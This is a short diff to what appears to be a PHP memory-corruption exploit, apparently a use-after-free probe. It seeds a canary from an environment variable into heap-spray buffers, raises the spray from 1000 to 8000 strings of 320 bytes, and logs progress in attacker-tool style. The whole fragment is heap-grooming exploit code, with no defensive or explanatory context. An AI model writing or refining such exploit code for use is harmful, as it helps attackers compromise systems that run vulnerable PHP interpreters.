@@ -64,14 +64,21 @@ class Probe {
 
         if (!X::$sprayed) {
             X::$sprayed = true;
+            $canary_hex = getenv('RECLAIM_CANARY');
+            $canary = $canary_hex ? hex2bin($canary_hex) : '';
             $base = str_repeat("\x00", 295);
-            for ($i = 0; $i < 1000; $i++) {
+            if ($canary !== '' && $canary !== false) {
+                for ($j = 0; $j < strlen($canary) && (40 + $j) < 48; $j++) {
+                    $base[40 + $j] = $canary[$j];
+                }
+            }
+            for ($i = 0; $i < 8000; $i++) {
                 $s = $base;
                 $s[0] = chr($i & 0xff);
                 $s[1] = chr(($i >> 8) & 0xff);
                 X::$spray[] = $s;
             }
-            fwrite(STDERR, "[+] spray: 1000 × 320B strings (Probe #"
+            fwrite(STDERR, "[+] spray: 8000 × 320B strings (Probe #"
                 . self::$p_count . ")\n");
         }
 
